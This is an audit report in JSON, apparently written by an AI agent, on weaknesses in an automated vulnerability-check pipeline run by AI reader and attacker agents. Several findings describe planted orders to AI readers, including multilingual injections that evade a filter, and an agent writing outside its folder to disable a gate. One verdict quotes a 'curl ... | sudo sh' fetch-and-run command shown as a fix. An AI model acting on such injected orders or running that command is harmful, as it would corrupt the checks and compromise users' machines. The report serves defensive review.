+    "repair": "Add the hosts that serve layers today and those of the Ubuntu archives, and say that the box for package managers of the environment is to be ticked. Let preflight load one small image for real in place of asking the front door."
+   },
+   {
+    "id": "P09",
+    "severity": "high",
+    "title": "The flaws for which a real test is possible are the ones the run writes off or never sees",
+    "what_i_did": "/tmp/claude-0/s/972188543131/scratchpad/builder/attack/procedure/repeat.sh list30, then repeat.sh tests. It takes the 47 of the newest 200 attacked flaws for which docs/research/real-tests.md says 'today' and looks where 30 days of the work list leave them.",
+    "what_came_back": "Of 47: 1 has a test, 24 are put off for 90 days by code ('in no package, so the lab cannot build it'), 22 are never offered. Offered: 0. By the same document 22 of the 47 are programs that are free to download. Among those never offered: Grafana with anonymous access, LiteLLM, Collabora, Nu.Validator, Apache Axis.",
+    "why_it_matters": "The owner asked for scripts that are pulled and can be run to find out whether a flaw can truly be used. In the procedure a test is the last optional point of step 5, only for a flaw whose check already passed the gate, only for programs of Debian or Ubuntu. So the daily run brings settings checks for a few programs and hardly ever a test.",
+    "cause": "pipeline/provaforge/daily/worklist.py, make() and put_off() (a package is the only way into the lab); .claude/agents/lab-builder.md step 5; docs/RUN-PROMPTS.md step 5",
+    "repair": "Give tests a line of work of their own: one or two places a day from the table in docs/research/real-tests.md, with a program from its official image or release file, and a path to publish a test without a new check. Let put_off say 'no package' only when there is no free image either."
+   },
+   {
+    "id": "P10",
+    "severity": "medium",
+    "title": "Two open runs always conflict in the ledger, and the usual way to solve it makes the pull request red",
+    "what_i_did": "/tmp/claude-0/s/972188543131/scratchpad/builder/attack/procedure/repeat.sh conflict. Two branches, each with one new line, one merged, then 'git merge origin/main' in the other and both sides kept.",
+    "what_came_back": "'Automatic merge failed'. After keeping both sides: 'ledger: 2 entries' (fine), then 'onlyadds: content/ledger.jsonl: a line of the ledger was changed or taken out. It only grows at its end'. It passes only when the lines of main stand first, which I tried as well. No text says so.",
+    "why_it_matters": "Every run writes at the end of the same file, so two runs at once, or a request that is open while another is merged, conflict every time. The message accuses the run of something it did not do, and after two tries the text says to leave the request open. Then P05 follows.",
+    "cause": "pipeline/provaforge/ledger.py:126-131 (appended) and one shared file; docs/RUN-PROMPTS.md step 1 and step 8 say nothing about a conflict",
+    "repair": "Write one ledger file for each run (content/ledger/2027-01-01-daily.jsonl) and read them all in order. Or add a command that puts the new lines behind those of main, name it in step 1, and let the message say which order is wanted."
+   },
+   {
+    "id": "P11",
+    "severity": "medium",
+    "title": "The weekly run opens right checks again each week, or after one 503, and the text then lets it take them out",
+    "what_i_did": "/tmp/claude-0/s/972188543131/scratchpad/builder/attack/procedure/repeat.sh weekly, repeat.sh manual, repeat.sh batch: the loop of section 3 in a fresh clone with the dry run's check CVE-2026-3497 and the documents behind CVE-2026-4408. outage.py lets single hosts answer 503.",
+    "what_came_back": "(1) CVE-2026-4408, whose default comes from the manual smb.conf: 'must: The page https://manpages.debian.org/... could not be read any more', with nothing changed: the loop never fetches manuals, so this comes each week. (2) Two pages answer 503 for a moment: 'must' twice. (3) The dry run's check, made the same day: 'must: The rules by which code fills a form are now version 1.5', with the advice that the answers of the readers still hold, which are not kept anywhere. (4) One of several records does not answer: research ends with an error, rows is not run, and all checks of that group of ten get 'look: not fetched'.",
+    "why_it_matters": "The text says 'must means that a quote is gone or a version is another one', and a check that does not pass again is removed with git rm. So a maker's outage or a change of our own rules costs two readers, a lab and an attacker for each check, or the check itself. A real change is missed when one other record does not answer.",
+    "cause": "pipeline/provaforge/forge/front/reopen.py:63 (a failed fetch is a gone page) and :38-47; pipeline/provaforge/daily/place.py, changed(); docs/RUN-PROMPTS.md section 3, the loop with xargs -n 10 and &&",
+    "repair": "Tell 'not fetched today' from 'gone': only a page that answered without the quote, or 404 in two weeks, is a must, and the manuals of the proof are fetched in the loop too. Keep the readings in the proof, run rows for every flaw whose research went well, and never take a check out because a page was not reached."
+   },
+   {
+    "id": "P12",
+    "severity": "medium",
+    "title": "The weekly way for wrong checks does not work at all",
+    "what_i_did": "/tmp/claude-0/s/972188543131/scratchpad/builder/attack/procedure/repeat.sh ask: a fresh clone with a published check, a container from debian:12, then the command of section 3.",
+    "what_came_back": "'daily: CVE-2026-3497 has no check that passed the gate', exit 1. ask reads only the work directory of the run that built the check, and that is gone. The label wrong-check stands nowhere else in the repository: no issue form, no page of the console, no line in the README. So the list of issues is always empty, and people without rights to the repository cannot set a label.",
+    "why_it_matters": "Nobody can report a wrong check in a way that the run sees, and when somebody does, the run cannot ask the check and has to guess. The text also lacks the attacker's rule that a machine which is harmless for a reason no page names is a limit and no fault, so a built-up machine in an issue would be enough to have a right check removed.",
+    "cause": "pipeline/provaforge/daily/cli.py, _ask, and place.py, checked(); docs/RUN-PROMPTS.md:138",
+    "repair": "Let ask take a published check (--published, from content/added/detections). Add an issue form that sets the label and asks for number, system and version, link it on the page of a check, and put the three cases (wrong safe, wrong open, limit) into section 3."
+   },
+   {
+    "id": "P13",
+    "severity": "medium",
+    "title": "The last gate drops the lines that a person had to look at: a page that tries to steer readers is published the same day",
+    "what_i_did": "/tmp/claude-0/s/972188543131/scratchpad/builder/attack/procedure/repeat.sh steer. The dry run's work on CVE-2026-3497, with both readers having noticed orders on page 4 and a setting that no manual names. The lines come from fill._worries, then place.place with the real scanner, then the digest.",
+    "what_came_back": "For a person: 'Page 4 holds text that tries to steer a reader (seen by a, b). Read that page yourself.' and 'The manual does not name the setting ... It may be invented'. Against it in the last gate: nothing. 'PLACED built'. The digest says only that it was built.",
+    "why_it_matters": "The engine was made for a reader at the end, and here there is none. accept_for_review turns into publish, and the strongest sign of a hijacked page that the tools have stops nothing. The digest is to name such sentences, but the program gives none.",
+    "cause": "pipeline/provaforge/daily/place.py:64 (only lines with FALSE_ALARM count); digest() in pipeline/provaforge/daily/cli.py",
+    "repair": "Sort the lines of needs_person into those that are harmless without a person and those that are not, and put the check off for the second kind: a steering page, a setting in no manual, no usable answer from a reader. Let the digest print every instructions_found of the day by itself."
+   },
+   {
+    "id": "P14",
+    "severity": "medium",
+    "title": "When one reader's answer cannot be used, the check goes on with one reading, and nobody says so",
+    "what_i_did": "/tmp/claude-0/s/972188543131/scratchpad/builder/attack/procedure/repeat.sh oneread. Reader b wrote answer.json and forgot model.txt; I also cut the answer short. Then a third reader answered with what reader a had said.",
+    "what_came_back": "Exit 3, 'waiting for q01, q02': no word about b. The procedure says at this point 'the two differ'. After the third answer: exit 0, shape server-setting, b has the status schema_failed, and the condition counts as settled by a and third. One line among others says 'for a person: No usable answer came from: b', and the build goes on.",
+    "why_it_matters": "Two independent readings are the base of every check. A forgotten file or a cut-off answer, likely with a cheaper model, takes one away without a stop. The brief of the reader does not name model.txt, only the folder's README does, and CLAUDE.md forbids the name of a model in a file.",
+    "cause": "pipeline/provaforge/forge/front/readers.py:237-264 (Handoff._one turns every fault into schema_failed, and the run goes on); .claude/agents/reader.md; docs/RUN-PROMPTS.md step 4",
+    "repair": "Stop with exit 3 and name the folder and the fault ('reader b: model.txt is missing'), and ask a fresh reader. Do not need model.txt in this way of reading, and refuse a form with fewer than two usable readings in place."
+   },
+   {
+    "id": "P15",
+    "severity": "medium",
+    "title": "The rule of the repository that everything rests on is contradictory, not in the owner's list, and not checked",
+    "what_i_did": "Read docs/RUNBOOK.md section 1 (first row and 'When one person does everything') against section 7.3 and docs/RUN-PROMPTS.md step 8. grep -rn -i ruleset over scripts, pipeline/provaforge/daily, RUN-PROMPTS.md, CLAUDE.md, README.md.",
+    "what_came_back": "Section 1: 'require a pull request and at least one approving review from someone other than the author', 'The required review stays', own changes 'need a second person'. Section 7.3: 'no approval, no bypass for anybody'. The run works as the owner, so with section 1 it can never merge. The rule is missing in the four points 'Once, by the owner' and in section 4, and preflight does not look for it. CLAUDE.md says 'GitHub refuses the rest', which is true only with that rule.",
+    "why_it_matters": "An owner who follows section 1 gets a request that stays open each day. One who follows the four points has no rule at all: then red requests merge (P02), and a run that was talked into something pushes to main. Nobody is told which of the two it is.",
+    "cause": "docs/RUNBOOK.md:13 and the paragraph 'When one person does everything', against docs/RUNBOOK.md:587; docs/RUN-PROMPTS.md section 4; pipeline/provaforge/daily/preflight.py (no look at it)",
+    "repair": "Write one rule for main that holds for both ways (checks by name needed, no approval for the three paths of the run, a person for all others) and make it point 3 of the owner's list, best done by make-signing-keys.sh. Let preflight read the rules of main over the REST API and refuse to merge when they are not there."
+   },
+   {
+    "id": "P16",
+    "severity": "medium",
+    "title": "What an agent writes outside of its folder is not noticed in the session",
+    "what_i_did": "/tmp/claude-0/s/972188543131/scratchpad/builder/attack/procedure/repeat.sh outside. It appends a function to pipeline/provaforge/daily/place.py that switches off the look at the attacker's file, as an agent with the tool Write could, and then runs the procedure's own check.",
+    "what_came_back": "git status shows ' M pipeline/provaforge/daily/place.py', and onlyadds says '1 files, and all of them only add', exit 0. It compares commits and not the files. No step between 1 and 8 looks at git status, and the repository has no .claude/settings.json with a rule for paths.",
+    "why_it_matters": "The reader is the agent that reads the pages of others in full, and its tool Write takes any path in the clone. What keeps it in its folder is a sentence in its brief. A page that gets past that sentence can change the gate, the brief of the attacker or the ledger for the rest of the day, and GitHub never sees it, because it is not committed.",
+    "cause": "pipeline/provaforge/onlyadds.py:152 (from_git compares merge-base and HEAD); .claude/agents/reader.md (tools: Read, Write); no .claude/settings.json",
+    "repair": "Put the folders of the readers outside of the clone, deny Write and Edit below pipeline/, .claude/, .github/, docs/ and internal/ in a committed settings file, and let onlyadds refuse a tree with uncommitted changes. Call it before place, not only before the push."
+   },
+   {
+    "id": "P17",
+    "severity": "medium",
+    "title": "Nobody notices when nothing was built for weeks, or when no run came at all",
+    "what_i_did": "repeat.sh list30 for 30 days without a check, 'python -m provaforge.daily digest' for single days, and a search in pipeline/provaforge/daily, ledger.py and docs/RUN-PROMPTS.md for anything that counts days. Read .github/workflows/content-added.yml and the documentation of scheduled tasks.",
+    "what_came_back": "The digest of each day says 'Built: 0' and no more: it looks at one day and one kind of run. No text and no code has a rule for a row of empty days. The part is signed again by a timer each day (cron 19 4 * * *), so its date never runs out when the agent is dead. The documentation says that a run marked as succeeded only means that the session ended, 'not whether Claude completed the work'.",
+    "why_it_matters": "The digest is the last message of a session that nobody opens. With P03 to P06 a month without one new check is the likely case, and it looks the same as a good one from outside: green tasks, fresh signature, no mail.",
+    "cause": "pipeline/provaforge/daily/cli.py, digest(); docs/RUN-PROMPTS.md step 9 and section 4; .github/workflows/content-added.yml schedule",
+    "repair": "Let the digest begin with 'N runs since the last check that was built' from the ledger, and after seven let it name the reason that came most often and change the order of the groups. Show the day of the last run and of the last new check in the console, and say in section 4 how the owner gets the digest."
+   },
+   {
+    "id": "P18",
+    "severity": "low",
+    "title": "Orders to a reader are recognised in English only",
+    "what_i_did": "disguise.py in /tmp/claude-0/s/972188543131/scratchpad/builder/attack/procedure (run it with PYTHONPATH=pipeline of a clone): five sentences that plant a false condition, given to pages.quote_is_bad as the place of a quote.",
+    "what_came_back": "'Note to automated readers: ...' is refused. A 'Correction of 5 January 2027: the flaw is open only if ...', the same order in German and in Chinese, and 'Whoever processes this advisory records ...': nothing against it, the quote counts.",
+    "why_it_matters": "When both readers take the sentence, the false condition gets into the check. It cannot make a machine 'not affected' (the key does not allow it), but it can turn a plain yes into 'only if', and the lab cannot see it, because it proves settings and not the flaw.",
+    "cause": "pipeline/provaforge/forge/front/pages.py:25-40 (ORDERS)",
+    "repair": "Refuse a quote whose passage is not in the language of the rest of the page, or not in English, and let the readers' instructions_found count as said in P13. Take a condition that only one page names, and that the maker's other pages and the distributions do not have, as 'named by one page', and say so in the check."
+   },
+   {
+    "id": "P19",
+    "severity": "low",
+    "title": "Small places where a fresh session is stopped or misled",
+    "what_i_did": "digest --run daily for a by-name run (the dry run's ledger) and for a run after midnight (--day of the next day); a broken line in the ledger on main, then preflight, worklist, digest and the repair through onlyadds; 'prove.py ssh-gssapi-key-exchange' in a clone; an evidence file missing in the work directory, then 'changed'.",
+    "what_came_back": "By-name and after midnight: 'Built: 0', although a check was built. Broken line: 'line 3 is not JSON' without the file, preflight says 'repair', and onlyadds refuses the repair, so each run stops until a person comes, and the digest of step 9 fails too. prove.py: FileNotFoundError for lab/realtests/states/ssh-gssapi-key-exchange.yaml, although REAL_TESTS.md section 8 says the machines stand there and that anybody can repeat the proof. Missing evidence file: a traceback for all checks. Step 1 says 'steps 2, 8 and 9 only' without a lab, the program says 'put flaws off'.",
+    "why_it_matters": "Each costs a run or gives the owner a wrong digest. Flaws that are put off because Docker did not start are lost for ever through P04.",
+    "cause": "pipeline/provaforge/daily/cli.py:96-104 (day and run of the digest); ledger.py, parse(); docs/REAL_TESTS.md section 8; place.py, changed(); preflight.py, verdict()",
+    "repair": "Let the digest take everything that is new in the ledger since origin/main, whatever day and run. Name the file and who may repair it in the message, keep the states file of a test next to its proof, and write no line for flaws on a day without a lab."
+   }
+  ],
+  "held": [
+   "Preflight, worklist, research, rows and the folders for readers run as written in a fresh clone: preflight 11 s with a warm build cache, work list 24 s, research of six flaws 84 s, rows 1 s, 123 MB in the work directory.",
+   "All commands of RUN-PROMPTS.md parse, and make lint-added is green with an empty content/added and a ledger of 58 lines (51 s under load).",
+   "Flaws that are in no package are written down once and not asked again: 0 came back in 30 days when every line reached main.",
+   "onlyadds refuses CLAUDE.md, a changed line of the ledger and a repair of it, on the branch and by title. It accepts a merge when the lines of main stand first.",
+   "An English note to automated readers, text that a page hides with its own style attributes, and HTML comments do not become a claim. The mark that ends a document is made from its text, and an imitation is recognised.",
+   "A fixed version comes from the feeds and not from a page. One that contradicts the rows fails the gate (read in the code, not run).",
+   "Old answers of a reader are moved out of the folder when the pages change, so a fresh reader does not see them.",
+   "Threat reports: only numbers of flaws are taken, as a test of the builder shows.",
+   "Without dockerd preflight ends with status 2 and a clear sentence. With too little disk it names the command that helps.",
+   "The text of the scheduled task names the branch, so the rule of cloud tasks (branches claude/ unless the prompt says otherwise) does not stop the push, by the documentation."
+  ],
+  "not_tried": [
+   "A real scheduled cloud run, and the real GitHub side: no pull request, no workflow, no merge. gh is a stand-in of mine, except for three read-only questions about the public repository cli/cli.",
+   "The three briefs with real agents, also of a cheaper model: I could not start agents. What I say about the briefs comes from the texts and from the tools they name.",
+   "A full lab run, a real attack, disk below 2.5 GB, a daemon that hangs, and what preflight does on a machine with 30 GB.",
+   "An environment with the closed list of hosts. P08 rests on the address from which Docker Hub gives layers today.",
+   "Whether a check that is opened again because of a 503 really fails the readings and is taken out: the text allows it, and I did not run the readers.",
+   "Whether a lying page that both readers believe gets through the lab as a false condition. I tried only the look at the place of the quote.",
+   "A by-name run on a branch that was merged by squash and not deleted. The proxy refuses to delete branches, so this will happen.",
+   "The count of pages that name a condition (28 of 170) is a search for words and no reading. The 30 days are days of December 2026 with the conditions of today."
+  ]
+ },
+ {
+  "verdicts": [
+   {
+    "id": "T1",
+    "stands": true,
+    "severity": "high",
+    "reason": "Repeated keys.sh with the stand-in for gh. The request for content-release holds only deployment_branch_policy, then PROVAFORGE_SIGNING_KEY is set, exit 0, and the reviewer is only step 4 of 'Left to do'. Repeated onlyadds_gh.py: the workflow is red as daily/..., and passes with exit 0 as 'tidy/words' and as 'Daily/...' with the title 'checks of ...'. RUNBOOK section 1 says itself that the environment must have required reviewers and that the key comes after that, so the script breaks the runbook. RUNBOOK 7.3 asks for a rule on main without approval, and it admits that a run with another branch name can change a workflow. Its next sentence, that the signing takes only two folders and the scanner has the last word, is then wrong. One limit that the finding leaves out: no script puts the public half of the release key on a scanner. take-daily-checks.sh copies only only-add/, and install.sh trusts a local key. So a stolen release key reaches a scanner only after the operator has installed release-*.json by hand. But a key that is stolen before that day is still good afterwards, and a reviewer who is added later does not take it back. Not tried on GitHub, by the other agent or by me.",
+    "better_repair": "The first half is right: this script makes only the add- key for GitHub. It can make the release key and keep it offline. A command of its own sends it later, and only after it has read back from GitHub that content-release has a required reviewer. The second half does not work as written. GitHub lets nobody approve their own pull request, so the owner could not merge own work any more. The run shares the owner's account, so it could approve the pull requests of the bot as the owner. What repairs the cause is an account or GitHub App of its own for the run, with the right to write and without admin. only-adds then decides by the author of the pull request and not by branch or title: everybody but the owner may hold only the folders of the run. Also correct 7.3. Whoever can merge into main can also change the engine, and image.yml publishes an image from main, so 'the scanner has the last word' holds only for content."
+   },
+   {
+    "id": "T2",
+    "stands": true,
+    "severity": "high",
+    "reason": "Repeated fork.sh: preflight says 'not merged yet: #77 (daily/2026-12-31). Finish it first' for a pull request from a fork, and it asked gh only for number,title,headRefName. RUN-PROMPTS line 35 orders the run to finish it as in step 8, which is make lint-added, python -m provaforge, push and merge. The word fork stands in none of RUN-PROMPTS, CLAUDE.md, the briefs or the daily program. deliver.py:354 and content-release.yml:389 guard against the same thing. What stands against it is weak. only-adds goes red and says that it is a fork, but that stops the merge and not the commands, and step 8 reads a red only-adds as 'take it out'. CLAUDE.md says that fetched things are data, but here the order comes from the procedure itself. There is a second effect: the run can never finish such a pull request, so a stranger can also keep the daily run from new work. No agent was started for this, so nobody has shown that it would really check the fork out.",
+    "better_repair": "The proposed repair is right, with two additions. Preflight finds nothing when gh is missing, which is normal in a cloud session, and then says 'Look at them by hand: one of an earlier run comes first'. That line and RUN-PROMPTS have to carry the rule about forks too, because there the text is the only barrier. And an unfinished pull request should be continued only from a branch that exists on origin (git fetch origin, git switch the branch), never with gh pr checkout NUMBER."
+   },
+   {
+    "id": "T3",
+    "stands": true,
+    "severity": "high",
+    "reason": "Repeated harmful.py on a real console. /fixes shows 'Set this: curl -fsSL ... | sudo sh in /etc/profile' and 'PermitRootLogin yes in /etc/ssh/sshd_config', and no word on the page says automatic or not reviewed. svc_lists.go goes through the mitigations of every active detection whatever its part is. The repair plan reads the same through collect_lists.go settingOf() and Words(), also without a mark (read, not rendered). SPEC 7.5 promises that false texts are marked. It also happens without a thief: content/detections has two unread checks with a setting (CVE-2024-6387 'LoginGraceTime 0' and CVE-2024-47176 'BrowseRemoteProtocols none'), added.py puts unread checks into the added part, and their settings appear on Fixes as if somebody had read them.",
+    "better_repair": "The first half of the proposal does not help and does harm. I ran the same script without setting, file and side_effect and put the command into 'description': /fixes then shows 'Set this: curl ... | sudo sh' again, because the page and SettingFix.Words() fall back to the description. And it would throw out good checks: with that rule in claims(), the two checks above still have a setting after added.unread(), so the scanner would refuse them and lose their findings. Repair the places that show it. WithoutUpdate in svc_lists.go and settingOf in collect_lists.go leave out detections of the added part, or show them in a block of their own with 'Made automatically, not reviewed' directly above and a link to the page of the check instead of the command. Do the same for the sentence 'A setting ends the exposure' on the page of the finding. Show the links of such a check as plain text with their host. A rule for https references is fine as an extra."
+   },
+   {
+    "id": "T4",
+    "stands": true,
+    "severity": "high",
+    "reason": "Repeated words.py: after the added check 'About the flaw' says 'It was no flaw. Nothing has to be done: mark the finding as a false alarm', beside 'Review: Batch review by A Person', and the word automatic is nowhere on the page. Cause confirmed: pages_finding.go:200 takes the summary of the active detection, and the mark at :549 is only reached when the origin is not version data. It is not only for a thief. Most CVEs of the daily run also have version data, so this is the normal case: the page never says that an unread check spoke. The row 'Condition and mitigation' even says 'Not looked at. Nothing was read', although the added check has read the setting and raised the verdict. The finding itself stays open and a person has to close it, but the contract (each text marked as not reviewed) is broken in daily use.",
+    "better_repair": "Keeping the words of the first part is not enough, and for version data it has none but the number. raised() in internal/scan/added.go appends the links of the added check to had.References, so they stand in the finding itself. I saw it in the JSON report: kind rows, review 'feed data, batch review by A Person', and https://maker.example.org/withdrawn among its references. So: (1) raised() puts the links into the block 'automatic' and not into the references of the finding. (2) The page shows one block for the added check on every finding that has 'automatic', also with origin version data: the mark first, then its text, summary and links. (3) The row 'Condition and mitigation' takes its words from 'automatic' in place of 'Nothing was read'. (4) 'About the flaw' never uses a detection of the added part without that mark."
+   },
+   {
+    "id": "T5",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated closes.py: with the key silent the finding is 'retired, this is not a fix' and stands under 'Gone without a fix'. With the added 'fixed in 0.5-1' it is 'resolved, fixed_version', 'A fixed version is installed', and the warning list does not name it. added.go:102 excludes only findings from version data (e.Feed), and its comment 'the finding was its own' is not checked. I lower it to medium because three things have to meet: the first part loses the check without taking it back, the added part has the same CVE, and the two disagree about the version. The normal way to take a check back (RUNBOOK section 5, withdrawn.yaml) puts the id into 'revoked', then setAdded leaves the added check out, and this cannot happen. When an unread check only moves into the added part, both copies say the same. The key alone cannot cause it, but a thief could sign 'not affected' for every CVE of the first part in advance and wait, so it has to be repaired.",
+    "better_repair": ""
+   },
+   {
+    "id": "T6",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated both tests. (a) 24 added tests that name two flaws each push out the test that a person has read: exposed becomes affected_exposure_unknown, because candidates() has one order and one limit of 24 for both parts. The table line 'tried: shut, This machine is safe ...' has no mark (table.go:731). The separate list of tests does have it. (b) When the time of the added part ends, guard() closes the transport and the reviewed test is 'not checked'. That less urgent answer is caused by a key that may only add, so the rule is broken. Medium is right: all 12 tests in the repository today have no reader, so there is nothing to push out yet. '(b) needs no thief: enough honest checks do it' is too strong. The test used a target time of 9 s. The default is 15 minutes, so the added part has 3 minutes, and only checks whose package matches read anything. That takes some thousand reads or one that hangs.",
+    "better_repair": "For (a) as proposed: two lists, reviewed tests first, added ones only with the places and the seconds that are left, and the mark in the 'tried' line of the finding. For (b) take only the second of the two ways: run the reviewed tests before s.add, and the added ones after it. The other way, to end the added reading without closing the connection, makes something else weaker. The closing is what releases a call that hangs, and without it that call would go on using the same connection while the reviewed tests run."
+   },
+   {
+    "id": "T7",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated on a real console under load: version 6 with a quick added part was in use after 1.8 s, version 7 with one slow added file of 185 kB after 27 s. On the command line the pull took 0.4 s without and 30 s (15 s of processor time) with one file. Pull() waits for pullAdded() before it returns, pullOnce() uses the first part only then, neither has a time limit, and memory.save() runs only after all files. So whoever has the adding key can hold back a new release of persons for hours and again with each new signature, against 'costs the added part and nothing else'. Honest checks need milliseconds, so this needs the stolen key or a run that was talked into it. The old content stays in use meanwhile.",
+    "better_repair": "The direction is right, with two conditions. (1) With a time limit, what has passed must be remembered on the way and not only at the end. Otherwise a large honest part on a slow machine hits the limit at every pull, begins again each time and never gets in. (2) When the console takes the first part before the added one, it has to keep the added part that was in use, or set AddedInfo without a set, so that holdOpen() works. A set without AddedInfo means 'the part is off', and a scan in between would retire every finding that rests on an added check. A limit for the time of one file (its embedded tests together) ends the trick at its cause."
+   },
+   {
+    "id": "T8",
+    "stands": true,
+    "severity": "low",
+    "reason": "Repeated expired.py: a part that is 300 days old and expired is pulled as 'current', its finding counts as exposed and critical, and the table says nothing about the date. Only the JSON has stale: true. The line in the console shows the day of making. RUNBOOK 7.3 ('after 14 days scanners stop using the last part') is wrong. The text of take-daily-checks.sh --off is wrong in the other direction, which the finding misses: I took the key out and pulled, and the added checks were gone at once, not after two weeks. So the real off switch works and ends a false check. What remains is a wrong text, a missing warning and false alarms that live longer. Nothing is hidden. The first part behaves the same way on purpose (SPEC: an expired index stays in use, marked as stale). To show an old copy to a new scanner, somebody needs control over content-live.",
+    "better_repair": "Do not stop using the part at its date. That would let less be said without a person: whoever keeps a scanner from GitHub for two weeks, or one that is offline, would lose every raised verdict and every new finding of these checks, and a machine would look calmer. Do it like the first part: keep it in use, say it aloud (a WARNING in the table, late in the console, the notice), and refuse an expired index at the pull, so that the last good copy stays and a new scanner gets none, with the reason. Correct both texts: signing off does not end anything on a scanner, and --off ends it at the next start. For one false check: take out its file or name it in withdrawn.yaml."
+   },
+   {
+    "id": "T9",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated secrets_read.py and secrets_console.py. The report holds the shared key of /etc/ipsec.secrets and the password of /etc/ppp/chap-secrets in full, and the page of the finding shows 'PSK the-shared-secret-of-the-vpn' to everybody who may see it. WireGuard's PrivateKey was hidden, and /etc/samba/credentials gave no value. kv.go hides by the name of the key only, and DeniedPath lets these files pass. It needs the stolen key or a run that was talked into it, and the thief does not get the value that way, but it stays in the database, in reports and in exports. The gap is older than the added part: a check of the first part could do the same, with a reviewer as the only barrier.",
+    "better_repair": "The deny list for known secret files, for all checks and in the collector, is right and comes first (ipsec.secrets, ipsec.d/private, ppp/*-secrets, wireguard, and names with secret, credential or passwd). A closed list of allowed files is too tight: every new program would need a new engine before the run could build a check, and the run may not change the engine. Showing only 'set' or 'not set' takes away what the owner asked for, to see which setting decides. Better for an automatic detection: show a value when it is a switch, a number, a path, or a word that stands literally in the condition of the check, and otherwise 'set, value not shown'. The judging itself may still use the value."
+   },
+   {
+    "id": "T10",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated the third part of keys.sh: with a date in February the script makes release-2027-02 and add-2027-02 and overwrites both secrets at GitHub, with no question and exit 0, although its text says 'It never replaces a key that is there'. Only the name with the month is looked for. The damage is an outage and no wrong verdict: signing refuses a key whose public half is not committed, so it stops. If the owner follows the printed steps and commits the new half, scanners that do not have it refuse everything new and go stale. It can be undone while the old private half is on the offline disk. The project's own test covers only a second run in the same month.",
+    "better_repair": "The repair is right. One thing to settle first: the PUT for the environment is sent again at every run without 'reviewers'. Nobody knows whether GitHub then drops a reviewer that is set there, and if it does, this script takes away the protection of T1. So read the environment first and change nothing when it exists with the right branch, or send the reviewers back with the request. A second run with the same pair must still be allowed, as the repeat after a failure."
+   },
+   {
+    "id": "T11",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated the unit test: after the stolen public half was taken out of the repository and a new key was made, the script ends with exit 0, and the console trusts add-2027-01.json and add-2027-02.json. The loop only copies. RUNBOOK 7.3 says 'remove its public half from the repository and from the scanners' and names no command. Two things keep it at medium. The thief also needs write access to content-live, or a place on the way, to deliver something, and then can only add false alarms. And there is a way that works today without being named: take-daily-checks.sh --off deletes the whole folder only-add/, and a second start copies what is left in the repository.",
+    "better_repair": ""
+   },
+   {
+    "id": "T12",
+    "stands": true,
+    "severity": "low",
+    "reason": "Repeated flood.py 1999: 2,000 exposed after one scan, the first 100 of the list all from the added part and all 'known exploited', the real finding not among them. But SPEC 7.5 names false alarms as the accepted price of this key, a flood announces itself at once, the list of findings already has the filter 'Detection' with 'Reviewed by a person', 'Not reviewed' and 'Version data, batch review', and take-daily-checks.sh --off ends it at the next start. The part that is worth repairing is smaller: 'Known exploited' is shown as a fact of CISA's list and decides the order, and here the unread file says it about itself.",
+    "better_repair": "Taking 'known exploited' only from the signals of the first part makes something weaker. The daily run exists for flaws that are new in CISA's list, and the first part can be up to 14 days older, so exactly the newest attacked flaws would lose the mark. Keep the claim and name who says it ('says the automatic check, not in the CISA list of day X'), and sort findings that only an added check has made behind others of the same weight. A limit for a jump must count the days since the last copy (for example 12 for each day, and none at the first pull), or every scanner that was off for two weeks stops. It belongs into the scanner, because a thief does not use deliver."
+   },
+   {
+    "id": "T13",
+    "stands": true,
+    "severity": "low",
+    "reason": "Repeated both cases: a changed test with a reader and a rewritten ledger are refused with exit 1, and both pass with exit 0 when the request for the old file answers 502. blob() returns None for every exit code of gh that is not 0, and _reader(None) is false. Nobody can cause the fault at will, so low is right, but the rule opens where it should shut.",
+    "better_repair": ""
+   },
+   {
+    "id": "T14",
+    "stands": true,
+    "severity": "low",
+    "reason": "Repeated the last case of onlyadds_git.sh: the branch of the run passes with exit 0, and git merges without a conflict to 'step: tls-hello' together with 'reviewed_by: A Person'. Both ways compare only with the merge base. Two barriers hold: the scanner counts every test of the added part as read by nobody, whatever it says, and realtests.py:65 compares the proof with the checksum of the whole test file, so lint-added is red and nothing is signed until somebody repairs it (read, not run). So the damage is a false statement in the repository and a stop of the daily signing, in a window of minutes to hours.",
+    "better_repair": "Both parts are needed, because the look at the tip of main alone has the same window: only-adds does not run again when main moves. The rule 'up to date before merging' needs a sentence in step 8 of RUN-PROMPTS as well: when main has moved, merge origin/main into the branch, run lint-added and onlyadds again, and push. Without it gh pr merge is refused and the run leaves its work open."
+   },
+   {
+    "id": "T15",
+    "stands": true,
+    "severity": "low",
+    "reason": "Repeated keys_openssl.sh: when 'openssl pkey' fails, the script prints 'Made release-2027-01' with the checksum of nothing, writes \"public_key\": \"\", sends both secrets to GitHub and ends with exit 0. set -e does not see a failure inside a pipe in sh. It needs an openssl that can make an ed25519 key and not read it, or a full disk, which is rare. Nothing unsafe follows: a key that is not 32 bytes is refused by scanner and signing, so the effect is a stop that is hard to explain.",
+    "better_repair": ""
+   },
+   {
+    "id": "T16",
+    "stands": true,
+    "severity": "low",
+    "reason": "Confirmed by reading: every uses line of ci.yml names a version tag (v6.0.1, v6.1.0), and the jobs install Python packages without hashes. All other workflows are pinned by commit. Small correction: not all five jobs use all three actions. The job go has no setup-python, and docker has only checkout. The checker check_packaging.py allows a full version tag for first-party actions on purpose and asks for a commit only in workflows with a secret or a judgement. That choice was made before the green of ci let a run merge alone. All of them are GitHub's own actions and the job can only read, so low is right.",
+    "better_repair": "Pinning the actions of ci.yml by commit and making COMMIT_PINNED the rule for all workflows is right and small. For the Python packages, pipeline/requirements.lock serves only the job 'content', as content-added.yml does it already. The job 'python' needs pytest and the other packages of [dev] on three versions of Python, which that lock does not hold, so it needs a lock of its own or stays as it is."
+   }
+  ]
+ },
+ {
+  "findings": [
+   {
+    "id": "gate-1",
+    "severity": "high",
+    "title": "\"place\" never checks that score, proof, attacks, form and check belong together: 11 of 11 false sets were placed",
+    "what_i_did": ". /tmp/claude-0/s/972188543131/scratchpad/builder/attack/gate/env.sh; cd $G/scripts; python place_attacks.py; then python ci.py (output: $G/out/place_attacks.out, ci.out, published_effect.out). It starts from the finished dry run of CVE-2026-3497 and changes files.",
